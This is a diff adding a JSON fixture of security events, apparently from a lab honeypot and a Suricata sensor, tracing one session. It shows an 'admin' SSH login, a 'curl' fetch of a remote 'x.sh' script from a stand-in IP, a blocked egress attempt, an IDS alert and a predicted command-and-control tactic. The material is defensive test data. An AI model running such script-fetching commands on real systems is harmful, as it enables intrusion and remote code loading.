@@ -1,0 +1,153 @@
+{
+  "items": [
+    {
+      "asset_id": "ast_01JF0000000000000000000001",
+      "data": {
+        "auth_result": "success",
+        "username": "admin"
+      },
+      "event_type": "auth_attempt",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000001",
+      "ingested_at": "2026-12-04T06:00:01Z",
+      "network": {
+        "dst_port": 22,
+        "proto": "tcp",
+        "src_ip": "203.0.113.50"
+      },
+      "provenance": {
+        "adapter_version": "0.1.0",
+        "dedup_key": "sha256:0000000000000000000000000000000000000000000000000000000000000001",
+        "raw_event_ref": "raw_01JF0000000000000000000001",
+        "source_file": "/var/log/phantom/blackspider.jsonl",
+        "source_offset": 512
+      },
+      "schema_version": "1.0",
+      "session_id": "s-7f3a",
+      "source": {
+        "sensor": "blackspider",
+        "sensor_id": "blackspider-01"
+      },
+      "source_time_raw": "2026-12-04T06:00:00+00:00",
+      "timestamp": "2026-12-04T06:00:00Z"
+    },
+    {
+      "asset_id": "ast_01JF0000000000000000000001",
+      "command_id": "s-7f3a-c1",
+      "data": {
+        "command": "curl -s https://198.51.100.7/x.sh"
+      },
+      "event_type": "command_observation",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000002",
+      "ingested_at": "2026-12-04T06:00:41Z",
+      "provenance": {
+        "adapter_version": "0.1.0",
+        "dedup_key": "sha256:0000000000000000000000000000000000000000000000000000000000000002",
+        "raw_event_ref": "raw_01JF0000000000000000000002",
+        "source_file": "/var/log/phantom/blackspider.jsonl",
+        "source_offset": 1024
+      },
+      "schema_version": "1.0",
+      "session_id": "s-7f3a",
+      "source": {
+        "sensor": "blackspider",
+        "sensor_id": "blackspider-01"
+      },
+      "source_time_raw": "2026-12-04T06:00:40+00:00",
+      "timestamp": "2026-12-04T06:00:40Z"
+    },
+    {
+      "asset_id": "ast_01JF0000000000000000000001",
+      "command_id": "s-7f3a-c1",
+      "data": {
+        "blocked": true
+      },
+      "event_type": "network_attempt",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000003",
+      "ingested_at": "2026-12-04T06:00:42Z",
+      "network": {
+        "dst_ip": "198.51.100.7",
+        "dst_port": 443,
+        "proto": "tcp"
+      },
+      "provenance": {
+        "adapter_version": "0.1.0",
+        "dedup_key": "sha256:0000000000000000000000000000000000000000000000000000000000000003",
+        "raw_event_ref": "raw_01JF0000000000000000000003",
+        "source_file": "/var/log/phantom/blackspider.jsonl",
+        "source_offset": 1536
+      },
+      "schema_version": "1.0",
+      "session_id": "s-7f3a",
+      "source": {
+        "sensor": "blackspider",
+        "sensor_id": "blackspider-01"
+      },
+      "source_time_raw": "2026-12-04T06:00:41+00:00",
+      "timestamp": "2026-12-04T06:00:41Z"
+    },
+    {
+      "data": {},
+      "event_type": "ids_alert",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000004",
+      "ingested_at": "2026-12-04T06:00:43Z",
+      "network": {
+        "community_id": "1:LQU9qZlK+B5F3KDmev6m5PMibrg=",
+        "dst_ip": "198.51.100.7",
+        "dst_port": 443,
+        "proto": "tcp",
+        "src_ip": "10.20.0.11",
+        "src_port": 51544
+      },
+      "provenance": {
+        "adapter_version": "0.1.0",
+        "dedup_key": "sha256:0000000000000000000000000000000000000000000000000000000000000004",
+        "raw_event_ref": "raw_01JF0000000000000000000004",
+        "source_file": "/var/log/phantom/suricata.jsonl",
+        "source_offset": 2048
+      },
+      "rule": {
+        "id": "9000101",
+        "name": "PHANTOM lab egress to unapproved destination",
+        "severity": "2"
+      },
+      "schema_version": "1.0",
+      "source": {
+        "sensor": "suricata",
+        "sensor_id": "suricata-01"
+      },
+      "source_time_raw": "2026-12-04T06:00:42+00:00",
+      "timestamp": "2026-12-04T06:00:42Z"
+    },
+    {
+      "asset_id": "ast_01JF0000000000000000000001",
+      "data": {
+        "probability": 0.62,
+        "tactic": "command-and-control"
+      },
+      "event_type": "tactic_prediction",
+      "evidence_type": "predicted",
+      "id": "evt_01JF0000000000000000000005",
+      "ingested_at": "2026-12-04T06:00:44Z",
+      "provenance": {
+        "adapter_version": "0.1.0",
+        "dedup_key": "sha256:0000000000000000000000000000000000000000000000000000000000000005",
+        "raw_event_ref": "raw_01JF0000000000000000000005",
+        "source_file": "/var/log/phantom/blackspider.jsonl",
+        "source_offset": 2560
+      },
+      "schema_version": "1.0",
+      "session_id": "s-7f3a",
+      "source": {
+        "sensor": "blackspider",
+        "sensor_id": "blackspider-01"
+      },
+      "source_time_raw": "2026-12-04T06:00:43+00:00",
+      "timestamp": "2026-12-04T06:00:43Z"
+    }
+  ],
+  "next_cursor": "2026-12-04T05:59:00.000000Z~evt_01JF0000000000000000000000"
+}
